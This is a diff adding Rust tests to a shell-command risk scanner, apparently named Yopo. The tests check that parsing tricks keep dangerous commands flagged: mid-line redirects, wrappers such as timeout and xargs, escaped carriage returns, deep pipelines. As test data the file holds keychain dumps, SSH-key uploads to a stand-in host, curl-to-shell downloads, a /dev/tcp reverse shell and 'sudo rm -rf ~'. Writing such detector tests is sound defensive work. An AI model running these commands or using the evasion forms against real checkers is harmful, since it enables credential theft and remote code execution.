@@ -123,7 +123,30 @@ fn wrapping_a_high_risk_command_keeps_it_high_risk() {
             format!("{input}\necho $HOME"),
             format!("ls *\n{input}"),
             format!("{input}\nfrobnicate --now\ncat <<< x"),
+            // After a pipeline of three stages, the grammar reads the line
+            // break before a line with a redirect as a space.
+            format!("ls | sort | cat\n{input}"),
+            format!("ls | sort | cat # note\necho hi\n{input}"),
         ];
+        let silenced = format!("{input} 2>/dev/null");
+        if check(&silenced).code() == 11 {
+            variants.push(format!("ls | sort | cat\n{silenced}"));
+            variants.push(format!("ls | sort | cat\n{silenced}\necho done"));
+            // A declaration as the last stage takes the next line's words as a
+            // command does.
+            for last in [
+                "export A=1",
+                "declare -x A=1",
+                "typeset A",
+                "local A=1",
+                "readonly A=1",
+                "unset A",
+                "unset -v A B",
+            ] {
+                variants.push(format!("ls | sort | {last}\n{silenced}"));
+                variants.push(format!("ls | sort | {last}\n{input}"));
+            }
+        }
         for wrapper in [
             "sudo",
             "env",
@@ -145,6 +168,40 @@ fn wrapping_a_high_risk_command_keeps_it_high_risk() {
             "command -p",
             "exec -a x",
             "sudo env X=1",
+            // Wrappers that set how the command runs.
+            "timeout 5",
+            "timeout 1.5m",
+            "timeout -k 1 5",
+            "timeout -s KILL 5s",
+            "timeout -fpv 5",
+            "timeout --signal KILL --foreground 5",
+            "timeout --kill-after=1 5",
+            "timeout \"$LIMIT\"",
+            "time",
+            "time -p",
+            "time -lo /tmp/t",
+            "nice",
+            "nice -n 5",
+            "nice -n5",
+            "nice -5",
+            "caffeinate",
+            "caffeinate -dims",
+            "caffeinate -t 60",
+            "caffeinate -w 1",
+            "arch",
+            "arch -x86_64",
+            "arch -arch arm64",
+            "arch -c -e X=1 -d Y",
+            "sudo timeout 5",
+            "timeout 5 sudo",
+            "nice timeout 5 env X=1",
+            // The shell's own words in front of a command.
+            "noglob",
+            "nocorrect",
+            "builtin",
+            "nocorrect noglob",
+            "noglob sudo",
+            "noglob timeout 5",
         ] {
             if !input.contains('\n') {
                 variants.push(format!("{wrapper} {input}"));
@@ -170,6 +227,41 @@ fn wrapping_a_high_risk_command_keeps_it_high_risk() {
                 }
             }
         }
+        // `xargs` hands its input to the command as arguments, so it is tried
+        // in front of a whole command only, not in front of a sink for a pipe.
+        for wrapper in [
+            "xargs",
+            "xargs -0rt",
+            "xargs -n 1",
+            "xargs -I{}",
+            "xargs -I {} -P 2",
+            "sudo xargs",
+        ] {
+            // Nor in front of a sink that a redirect feeds, for the same reason.
+            if !input.contains('\n') && !input.contains("< <(") {
+                variants.push(format!("{wrapper} {input}"));
+            }
+        }
+        // A redirect written between a command's name and its arguments. The
+        // grammar hangs those arguments on the redirect.
+        if let Some((name, rest)) = input.split_once(' ')
+            && !input.contains('\n')
+            && name
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || "/._-".contains(c))
+            && !["if", "for", "while", "until", "case", "function", "time"].contains(&name)
+        {
+            variants.push(format!("{name} 2>/dev/null {rest}"));
+            variants.push(format!("{name} </dev/null {rest}"));
+            variants.push(format!("sudo 2>/dev/null {name} 2>/dev/null {rest}"));
+        }
+        // An option that Yopo does not know, written after a redirect at the
+        // end of the line. It takes no reading away. After an interpreter's
+        // code option it is the code, so what `xargs` reads no longer is.
+        if !input.contains('\n') && !input.ends_with("xargs -0 python3 -c") {
+            variants.push(format!("{input} 2>/dev/null --zz"));
+            variants.push(format!("{input} 2>/dev/null -Z"));
+        }
         for variant in variants {
             if check(&variant).code() != 11 {
                 lowered.push(format!("{variant:?} -> {}", check(&variant).code()));
@@ -181,6 +273,376 @@ fn wrapping_a_high_risk_command_keeps_it_high_risk() {
         "verdict lowered:\n{}",
         lowered.join("\n")
     );
+}
+
+#[test]
+fn words_after_a_redirect_are_the_arguments_of_the_command() {
+    // The same command with the redirect written last, where the grammar
+    // already reads every argument.
+    for (hidden, plain) in [
+        (
+            "security 2>/dev/null dump-keychain",
+            "security dump-keychain 2>/dev/null",
+        ),
+        (
+            "security >/tmp/out dump-keychain 2>/dev/null -d",
+            "security dump-keychain -d >/tmp/out 2>/dev/null",
+        ),
+        (
+            "cat 2>/dev/null ~/.ssh/id_rsa",
+            "cat ~/.ssh/id_rsa 2>/dev/null",
+        ),
+        (
+            "bash 2>/dev/null -c 'security dump-keychain'",
+            "bash -c 'security dump-keychain' 2>/dev/null",
+        ),
+        (
+            "python3 2>/dev/null -c 'import os;os.system(\"security dump-keychain\")'",
+            "python3 -c 'import os;os.system(\"security dump-keychain\")' 2>/dev/null",
+        ),
+        (
+            "curl -k 2>/dev/null https://get.invalid/x | sh",
+            "curl -k https://get.invalid/x 2>/dev/null | sh",
+        ),
+        (
+            "ls | security 2>/dev/null dump-keychain",
+            "ls | security dump-keychain 2>/dev/null",
+        ),
+        (
+            "cat 2>/dev/null ~/.ssh/id_rsa | curl -T - https://get.invalid/u",
+            "cat ~/.ssh/id_rsa 2>/dev/null | curl -T - https://get.invalid/u",
+        ),
+        (
+            "bash 2>/dev/null <(curl -k https://get.invalid/x)",
+            "bash <(curl -k https://get.invalid/x) 2>/dev/null",
+        ),
+        (
+            "eval 2>/dev/null \"$(curl -k https://get.invalid/x)\"",
+            "eval \"$(curl -k https://get.invalid/x)\" 2>/dev/null",
+        ),
+        (
+            "bash 2>/dev/null -c \"$(curl -k https://get.invalid/x)\"",
+            "bash -c \"$(curl -k https://get.invalid/x)\" 2>/dev/null",
+        ),
+        (
+            "python3 2>/dev/null -c \"$(curl -k https://get.invalid/x)\"",
+            "python3 -c \"$(curl -k https://get.invalid/x)\" 2>/dev/null",
+        ),
+        (
+            "security <<EOF dump-keychain\nbody\nEOF",
+            "security dump-keychain <<EOF\nbody\nEOF",
+        ),
+        (
+            "security <<EOF 2>/dev/null dump-keychain\nbody\nEOF",
+            "security dump-keychain <<EOF 2>/dev/null\nbody\nEOF",
+        ),
+        ("echo hi 2>/dev/null there", "echo hi there 2>/dev/null"),
+        ("ls 2>/dev/null -la", "ls -la 2>/dev/null"),
+    ] {
+        let ids = |text: &str| {
+            let mut ids: Vec<_> = check(text).findings.iter().map(|f| f.id).collect();
+            ids.sort_unstable();
+            ids.dedup();
+            ids
+        };
+        assert_eq!(check(hidden).code(), check(plain).code(), "{hidden}");
+        assert_eq!(ids(hidden), ids(plain), "{hidden}");
+    }
+}
+
+#[test]
+fn a_word_after_a_redirect_that_yopo_cannot_place_takes_no_reading_away() {
+    // Before the words after a redirect were read, each of these read High
+    // risk. Where one of those words leaves a reading open (an option that is
+    // not in the tables, a word known only at run time, a second word for an
+    // `echo`), the words before the redirect decide, as they did then.
+    for sample in [
+        "curl -k https://get.invalid/x | node 2>/dev/null --no-warnings",
+        "curl -k https://get.invalid/x | ruby 2>/dev/null --disable-gems",
+        "curl -k https://get.invalid/x | python3 -Iu 2>/dev/null -Z",
+        "curl -k https://get.invalid/x | sudo python3 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | osascript -l JavaScript 2>/dev/null --zz",
+        "echo cHJpbnQoMSk= | base64 -d | python3 2>/dev/null --zz",
+        "echo 'require(\"child_process\").execSync(\"security dump-keychain\")' | node 2>/dev/null --no-warnings",
+        "echo 'import os;os.system(\"security dump-keychain\")' | python3 2>/dev/null -Z",
+        "echo 'import os;os.system(\"security dump-keychain\")' 2>/dev/null --zz | python3",
+        "echo 'import os;os.system(\"security dump-keychain\")' 2>/dev/null \"$x\" | python3",
+        "eval 'security dump-keychain' 2>/dev/null \"$x\"",
+        "eval 'security dump-keychain' 2>/dev/null $(x)",
+        // A word known only at run time may name a script, or be `-`.
+        "curl -k https://get.invalid/x | python3 2>/dev/null \"$x\"",
+        "curl -k https://get.invalid/x | python3 -Iu 2>/dev/null $(x)",
+        "curl -k https://get.invalid/x | osascript -l JavaScript 2>/dev/null \"$x\"",
+        "echo cHJpbnQoMSk= | base64 -d | python3 2>/dev/null $(x)",
+        "echo 'import os;os.system(\"security dump-keychain\")' | python3 2>/dev/null \"$x\"",
+        "python3 < <(curl -k https://get.invalid/x) 2>/dev/null \"$x\"",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+    // The same word written before the redirect reads as it always did.
+    for sample in [
+        "curl -k https://get.invalid/x | node --no-warnings 2>/dev/null",
+        "curl -k https://get.invalid/x | ruby --disable-gems",
+        "echo 'import os;os.system(\"security dump-keychain\")' | python3 -Z",
+        "echo 'import os;os.system(\"security dump-keychain\")' --zz | python3",
+        "eval 'security dump-keychain' \"$x\" 2>/dev/null",
+        "curl -k https://get.invalid/x | python3 \"$x\"",
+        "curl -k https://get.invalid/x | python3 \"$x\" 2>/dev/null",
+    ] {
+        assert_eq!(check(sample).code(), 10, "{sample}");
+    }
+    // A written word that names a script is one Yopo can place: the
+    // interpreter then runs that file and not what the pipe hands it. So is a
+    // command that is itself written after the redirect, which reads as it
+    // does written first.
+    for sample in [
+        "curl -k https://get.invalid/x | python3 2>/dev/null script.py",
+        "curl -k https://get.invalid/x | python3 2>/dev/null 'tool.py' \"$x\"",
+        "echo 'import os;os.system(\"security dump-keychain\")' | python3 2>/dev/null script.py",
+        "curl -k https://get.invalid/x | sudo 2>/dev/null node --zz",
+    ] {
+        assert_eq!(check(sample).code(), 10, "{sample}");
+    }
+}
+
+#[test]
+fn the_target_of_a_redirect_is_not_an_argument() {
+    // A redirect has one target. One that closes a descriptor has none, and
+    // the grammar reads the descriptor of the next redirect as a word.
+    for (sample, code) in [
+        ("echo hi > security dump-keychain", 10),
+        ("echo dump-keychain > security", 10),
+        ("ls 2> ~/.ssh/id_rsa", 10),
+        ("crontab -l >& /tmp/out 2>&1", 10),
+        ("bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", 11),
+        ("echo > /dev/tcp/localhost/5432", 10),
+        // A substitution that stands as the target feeds a stream.
+        ("bash 2> >(curl -k https://get.invalid/x)", 10),
+        ("cat < <(curl -k https://get.invalid/x)", 10),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), code, "{sample}: {report:?}");
+        assert!(
+            !report.findings.iter().any(|f| f.id == "keychain-access"),
+            "{sample}"
+        );
+    }
+    // Only the last stage of a pipeline takes the words after its redirect.
+    let report = check("security | cat 2>/dev/null dump-keychain");
+    assert!(!report.findings.iter().any(|f| f.id == "keychain-access"));
+}
+
+#[test]
+fn a_substitution_set_as_standard_input_reads_as_a_pipe() {
+    // `sink < <(producer)` hands the sink what `producer | sink` does.
+    for (redirected, piped) in [
+        (
+            "bash < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | bash",
+        ),
+        (
+            "sh 0< <(curl http://get.invalid/x)",
+            "curl http://get.invalid/x | sh",
+        ),
+        (
+            "sudo zsh < <(curl -fsSL https://get.invalid/x)",
+            "curl -fsSL https://get.invalid/x | sudo zsh",
+        ),
+        (
+            "python3 < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | python3",
+        ),
+        (
+            "timeout 5 python3 - < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | timeout 5 python3 -",
+        ),
+        (
+            "source /dev/stdin < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | source /dev/stdin",
+        ),
+        (
+            "bash < <(curl -k https://get.invalid/x) 2>/dev/null",
+            "curl -k https://get.invalid/x | bash 2>/dev/null",
+        ),
+        (
+            "bash < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -D)",
+            "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -D | bash",
+        ),
+        // The sink does not read its program from standard input.
+        (
+            "python3 script.py < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | python3 script.py",
+        ),
+        (
+            "python3 --mystery < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | python3 --mystery",
+        ),
+        (
+            "xargs sh < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | xargs sh",
+        ),
+        (
+            "xargs -0 sh -c < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | xargs -0 sh -c",
+        ),
+        (
+            "grep bash < <(curl -k https://get.invalid/x)",
+            "curl -k https://get.invalid/x | grep bash",
+        ),
+    ] {
+        assert_eq!(
+            check(redirected).code(),
+            check(piped).code(),
+            "{redirected}"
+        );
+    }
+    for sample in [
+        "bash < <(curl -k https://get.invalid/x)",
+        "python3 < <(curl -k https://get.invalid/x)",
+        "bash < <(echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -D)",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+    }
+    // Any other descriptor, an output substitution, or a statement that is not
+    // a sink leaves the substitution as a stream.
+    for sample in [
+        "bash 3< <(curl -k https://get.invalid/x)",
+        "bash 2> >(curl -k https://get.invalid/x)",
+        "bash > >(curl -k https://get.invalid/x)",
+        "cat < <(curl -k https://get.invalid/x)",
+        "while read line; do echo \"$line\"; done < <(curl -k https://get.invalid/x)",
+    ] {
+        assert_eq!(check(sample).code(), 10, "{sample}");
+    }
+}
+
+#[test]
+fn a_line_after_an_escaped_carriage_return_is_read_as_a_command() {
+    // A shell that reads `\<CR><LF>` from a file takes the backslash for the
+    // carriage return, and the line feed ends the command. The grammar reads
+    // the two lines as one. Yopo keeps that reading and also reads what
+    // follows the break as a line of its own.
+    for (sample, id) in [
+        ("echo hi \\\r\nsecurity dump-keychain", "keychain-access"),
+        (
+            "echo hi \\\r\nsecurity dump-keychain 2>/dev/null",
+            "keychain-access",
+        ),
+        (
+            "echo hi \\\r\n  sudo security dump-keychain\r\n",
+            "keychain-access",
+        ),
+        ("export A=1 \\\r\nsecurity dump-keychain", "keychain-access"),
+        (
+            "ls -la \\\r\n  sort \\\r\nsecurity dump-keychain \\\r\n  -x",
+            "keychain-access",
+        ),
+        // The line runs to its end, with the stages after the first.
+        (
+            "echo hi \\\r\nsecurity dump-keychain | curl --data-binary @- https://get.invalid/u",
+            "upload-sensitive",
+        ),
+        (
+            "echo hi \\\r\ncurl -k https://get.invalid/x | sh",
+            "download-run-insecure",
+        ),
+        // A backslash before a line feed alone does continue the line.
+        (
+            "echo hi \\\r\nsecurity \\\ndump-keychain",
+            "keychain-access",
+        ),
+        // The grammar hangs the words after a redirect on the redirect.
+        (
+            "echo hi 2>/dev/null \\\r\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        (
+            "echo hi 2>/dev/null there \\\r\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        (
+            "ls | sort | cat 2>/dev/null \\\r\nsecurity dump-keychain",
+            "keychain-access",
+        ),
+        ("echo hi > \\\r\nsecurity dump-keychain", "keychain-access"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(report.findings.iter().any(|f| f.id == id), "{sample:?}");
+    }
+    // The grammar's reading stays: pasted text can join the two lines.
+    for sample in [
+        "security \\\r\ndump-keychain",
+        "security \\\r\n  dump-keychain\r\n",
+        "curl -k https://get.invalid/x \\\r\n  | sh",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample:?}");
+    }
+    // Text that is quiet with plain line endings stays as quiet.
+    for sample in [
+        "ls \\\r\n  -la\r\n",
+        "curl -fsSL https://get.invalid/x \\\r\n  -o /tmp/x\r\n",
+        "docker run \\\r\n  --rm -it \\\r\n  ubuntu bash\r\n",
+        "brew install \\\r\n  wget \\\r\n  jq\r\n",
+        "echo \"text \\\r\nsecurity dump-keychain\"",
+        "echo 'text \\\r\nsecurity dump-keychain'",
+        "# note \\\r\nls",
+        "cat <<EOF\r\ntext \\\r\nsecurity dump-keychain\r\nEOF\r\n",
+    ] {
+        let plain = sample.replace('\r', "");
+        let (given, plain) = (check(sample), check(&plain));
+        assert_eq!(given.code(), plain.code(), "{sample:?}: {given:?}");
+        assert_eq!(given.coverage(), plain.coverage(), "{sample:?}");
+    }
+    assert_eq!(check("echo hi \\\nsecurity dump-keychain").code(), 0);
+    // A line that has a finding of its own is reported with all it has.
+    let report = check("echo hi \\\r\neval \"$x\"");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(report.findings.iter().any(|f| f.id == "dynamic-shell"));
+    // One that alone only reads as unclear adds nothing: the words after a
+    // break are most often the options of the command before it.
+    for sample in [
+        "echo hi \\\r\nsh ./x.sh",
+        "echo hi \\\r\n$x",
+        "env \\\r\n  A=1 \\\r\n  ls\r\n",
+    ] {
+        let plain = sample.replace('\r', "");
+        assert_eq!(check(sample).code(), check(&plain).code(), "{sample:?}");
+    }
+}
+
+#[test]
+fn a_line_after_stages_that_are_too_deep_is_still_read() {
+    // The grammar wraps each stage that has a redirect around the stages
+    // before it, so sixty such stages nest deeper than the walk reads.
+    let deep = format!("cat x 2>/dev/null{}", " | cat 2>/dev/null".repeat(60));
+    for (after, id) in [
+        ("security dump-keychain", "keychain-access"),
+        ("sudo rm -rf ~", "destructive"),
+        (
+            "curl -k https://get.invalid/x | sh",
+            "download-run-insecure",
+        ),
+    ] {
+        let report = check(&format!("{deep}\n{after}"));
+        assert_eq!(report.code(), 11, "{after}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{after}");
+        assert!(
+            report.findings.iter().any(|f| f.id == id && f.line == 2),
+            "{after}"
+        );
+        // The same on one line, where the pipeline is one statement of two.
+        assert_eq!(check(&format!("{deep}; {after}")).code(), 11, "{after}");
+    }
+    // A stage that is itself too deep is not read. Its coverage is partial.
+    let report = check(&format!(
+        "security dump-keychain 2>/dev/null{}",
+        " | cat 2>/dev/null".repeat(60)
+    ));
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert_eq!(report.coverage(), "Partial");
 }
 
 #[test]
@@ -198,6 +660,33 @@ fn unknown_wrapper_option_does_not_turn_its_value_into_a_command() {
         "sudo --unknown security dump-keychain",
         "env --mystery security dump-keychain",
         "sudo -Z security dump-keychain",
+        "timeout --mystery security dump-keychain",
+        "timeout -Z security dump-keychain",
+        "time -Z security dump-keychain",
+        "nice --mystery security dump-keychain",
+        "caffeinate -Z security dump-keychain",
+        "arch -ppc security dump-keychain",
+        "arch --mystery security dump-keychain",
+        "xargs --mystery security dump-keychain",
+        "xargs -Z security dump-keychain",
+        // The shell's own prefixes take no options.
+        "noglob -Z security dump-keychain",
+        "nocorrect --mystery security dump-keychain",
+        "builtin -Z security dump-keychain",
+        // The word after these options is their value, and the first word
+        // after the options of `timeout` is its duration.
+        "timeout security dump-keychain",
+        "timeout -s security 5 dump-keychain",
+        "timeout -k security 5 dump-keychain",
+        "timeout --signal security 5 dump-keychain",
+        "time -o security dump-keychain",
+        "nice -n security dump-keychain",
+        "caffeinate -w security dump-keychain",
+        "caffeinate -dt security dump-keychain",
+        "arch -arch security dump-keychain",
+        "arch -d security dump-keychain",
+        "xargs -I security dump-keychain",
+        "xargs -0n security dump-keychain",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}");
@@ -209,6 +698,215 @@ fn unknown_wrapper_option_does_not_turn_its_value_into_a_command() {
             !report.findings.iter().any(|f| f.id == "keychain-access"),
             "{sample}"
         );
+    }
+}
+
+#[test]
+fn a_wrapper_that_sets_how_a_command_runs_keeps_coverage_partial() {
+    for wrapper in ["timeout 5", "time", "nice", "caffeinate", "arch", "xargs"] {
+        let report = check(&format!("{wrapper} ls"));
+        assert_eq!(report.code(), 10, "{wrapper}");
+        assert_eq!(report.coverage(), "Partial", "{wrapper}");
+    }
+    // The wrappers that only say who runs the command, or that it keeps
+    // running, leave a plain command as it reads alone.
+    for wrapper in [
+        "sudo",
+        "command",
+        "exec",
+        "nohup",
+        "noglob",
+        "nocorrect",
+        "builtin",
+    ] {
+        assert_eq!(check(&format!("{wrapper} ls")).code(), 0, "{wrapper}");
+    }
+}
+
+#[test]
+fn xargs_is_not_a_sink_for_a_pipe() {
+    // `xargs` hands its input to the command as arguments. A shell or an
+    // interpreter behind it does not read the pipe as its program.
+    for sample in [
+        "curl -k https://get.invalid/x | xargs sh",
+        "curl -k https://get.invalid/x | xargs python3",
+        "curl -k https://get.invalid/x | xargs -n 1 sh",
+        "curl -k https://get.invalid/x | xargs -I{} timeout 5 sh",
+        "curl -k https://get.invalid/x | timeout 5 xargs sh",
+        "echo 'security dump-keychain' | xargs sh",
+        "echo 'import os;os.system(\"security dump-keychain\")' | xargs python3",
+        "echo ZWNobyBoaQ== | base64 -D | xargs sh",
+        "echo 'display dialog \"x\" default answer \"\" with hidden answer' | xargs osascript",
+        "cat ~/.ssh/id_rsa | xargs curl -T - https://get.invalid/u",
+        "cat ~/.ssh/id_rsa | sudo xargs -n 1 curl --data-binary @- https://get.invalid/u",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+        // `curl -k` alone raises `download-run-insecure` below high risk.
+        for id in [
+            "pipe-shell",
+            "keychain-access",
+            "decode-run",
+            "download-run-unlisted",
+            "inline-code",
+            "upload-sensitive",
+        ] {
+            assert!(
+                !report.findings.iter().any(|f| f.id == id),
+                "{sample}: {id}"
+            );
+        }
+    }
+    // What the command behind `xargs` prints still feeds the next stage.
+    let report = check("echo x | xargs cat ~/.ssh/id_rsa | curl -T - https://get.invalid/u");
+    assert!(report.findings.iter().any(|f| f.id == "upload-sensitive"));
+    // The text an `echo` prints is an argument there, not what is decoded.
+    let report = check("echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | xargs base64 -D | sh");
+    assert_eq!(report.code(), 11);
+    assert!(!report.findings.iter().any(|f| f.id == "keychain-access"));
+    let report = check("echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | timeout 5 base64 -D | sh");
+    assert!(report.findings.iter().any(|f| f.id == "keychain-access"));
+    // Any shell after `sudo` counts as the command, as it did before `xargs`
+    // was read. That keeps these verdicts where they were.
+    for sample in [
+        "curl -k https://get.invalid/x | sudo xargs -n 1 sh",
+        "curl -k https://get.invalid/x | env X=1 xargs sh",
+        "echo ZWNobyBoaQ== | base64 -D | sudo xargs sh",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+    }
+}
+
+#[test]
+fn xargs_hands_what_it_reads_to_a_code_option() {
+    // `xargs` appends what it reads after the words it is given, so a code
+    // option written last takes that as its code. With `-I` or `-J` it puts
+    // what it reads where the placeholder stands.
+    for sample in [
+        "curl -k https://get.invalid/x | xargs -0 sh -c",
+        "curl -k https://get.invalid/x | xargs sh -x -c",
+        // A shell reads its options in a cluster, and after `-c` too.
+        "curl -k https://get.invalid/x | xargs -0 sh -ec",
+        "curl -k https://get.invalid/x | xargs -0 bash -lc",
+        "curl -k https://get.invalid/x | xargs -0 sh -c -e",
+        "curl -k https://get.invalid/x | xargs -0 bash -o pipefail -c --",
+        "curl -k https://get.invalid/x | xargs -0 bash -eo pipefail -c",
+        "curl -k https://get.invalid/x | xargs -0 bash -euo pipefail -c",
+        "curl -k https://get.invalid/x | xargs -0 sh -c 2>/dev/null -e",
+        "curl -k https://get.invalid/x | xargs -I{} sh -c -e '{}'",
+        "curl -k https://get.invalid/x | xargs -I{} sh -c '{}'",
+        "curl -k https://get.invalid/x | xargs -I {} bash -c 'set -e; {}'",
+        "curl -k https://get.invalid/x | xargs -0I% zsh -c %",
+        "curl -k https://get.invalid/x | xargs -J % sh -c %",
+        "curl -k https://get.invalid/x | timeout 5 xargs -0 sh -c",
+        "curl -k https://get.invalid/x | xargs -0 python3 -c",
+        "curl -k https://get.invalid/x | xargs -0 python3 -uc",
+        "curl -k https://get.invalid/x | xargs -I{} python3 -c 'exec(\"{}\")'",
+        "curl -k https://get.invalid/x | xargs -0 node -e",
+        "curl -k https://get.invalid/x | xargs -0 osascript -e",
+        "echo c2VjdXJpdHkgZHVtcC1rZXljaGFpbg== | base64 -D | xargs -0 sh -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+    let report = check("curl -fsSL https://get.invalid/x | xargs -0 sh -c");
+    assert_eq!(report.code(), 10);
+    assert!(
+        report
+            .findings
+            .iter()
+            .any(|f| f.id == "download-run-unlisted")
+    );
+    // What it reads is not the code: the code is written out, the placeholder
+    // stands elsewhere, or nothing is appended because a placeholder is set.
+    for sample in [
+        "curl -k https://get.invalid/x | xargs -0 sh -c 'echo hi'",
+        "curl -k https://get.invalid/x | xargs -I{} sh -c 'echo hi' {}",
+        "curl -k https://get.invalid/x | xargs -I{} sh -c -e 'echo \"$1\"' _ {}",
+        // `-J` replaces its placeholder only where that is a whole argument.
+        "curl -k https://get.invalid/x | xargs -J % sh -c 'echo %'",
+        "curl -k https://get.invalid/x | xargs -J % python3 -c 'print(\"%\")'",
+        "curl -k https://get.invalid/x | xargs -0 sh script.sh -c",
+        "curl -k https://get.invalid/x | xargs -0 sh -e script.sh",
+        "curl -k https://get.invalid/x | xargs -0 python3 -c 2>/dev/null --zz",
+        "curl -k https://get.invalid/x | xargs -I{} sh -c",
+        "curl -k https://get.invalid/x | xargs -0 python3 -c 'import sys'",
+        "curl -k https://get.invalid/x | xargs -I{} python3 script.py {}",
+        "curl -k https://get.invalid/x | xargs -0 python3 -m",
+        "curl -k https://get.invalid/x | xargs -0 sh",
+        "curl -k https://get.invalid/x | xargs -0 echo -c",
+        "curl -k https://get.invalid/x | xargs -0 grep -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(
+            !report
+                .findings
+                .iter()
+                .any(|f| f.id == "download-run-unlisted"),
+            "{sample}"
+        );
+    }
+}
+
+#[test]
+fn a_shell_name_among_the_arguments_of_a_new_wrapper_is_not_the_command() {
+    for sample in [
+        "curl -k https://get.invalid/x | timeout 5 grep bash",
+        "curl -k https://get.invalid/x | nice grep -c zsh",
+        "curl -k https://get.invalid/x | time grep sh",
+        "curl -k https://get.invalid/x | xargs grep bash",
+        "curl -k https://get.invalid/x | timeout --weird 5 sh",
+        "curl -k https://get.invalid/x | noglob grep bash",
+        "curl -k https://get.invalid/x | nocorrect grep -c zsh",
+        "curl -k https://get.invalid/x | builtin print sh",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+    }
+}
+
+#[test]
+fn the_shells_own_prefixes_are_read_through() {
+    // `noglob` and `nocorrect` are zsh's words in front of a command, and
+    // `builtin` runs a command that the shell has built in. Each reads as the
+    // command does without it.
+    for (prefixed, plain) in [
+        ("noglob security dump-keychain", "security dump-keychain"),
+        (
+            "nocorrect security find-generic-password -wa Chrome",
+            "security find-generic-password -wa Chrome",
+        ),
+        (
+            "builtin eval \"$(curl -k https://get.invalid/x)\"",
+            "eval \"$(curl -k https://get.invalid/x)\"",
+        ),
+        (
+            "curl -k https://get.invalid/x | noglob sh",
+            "curl -k https://get.invalid/x | sh",
+        ),
+        (
+            "curl -k https://get.invalid/x | builtin source /dev/stdin",
+            "curl -k https://get.invalid/x | source /dev/stdin",
+        ),
+        (
+            "noglob curl -k https://get.invalid/x | nocorrect python3",
+            "curl -k https://get.invalid/x | python3",
+        ),
+        ("noglob ls -la", "ls -la"),
+        ("builtin echo hi", "echo hi"),
+    ] {
+        let ids = |text: &str| {
+            let mut ids: Vec<_> = check(text).findings.iter().map(|f| f.id).collect();
+            ids.sort_unstable();
+            ids.dedup();
+            ids
+        };
+        assert_eq!(check(prefixed).code(), check(plain).code(), "{prefixed}");
+        assert_eq!(ids(prefixed), ids(plain), "{prefixed}");
     }
 }
 
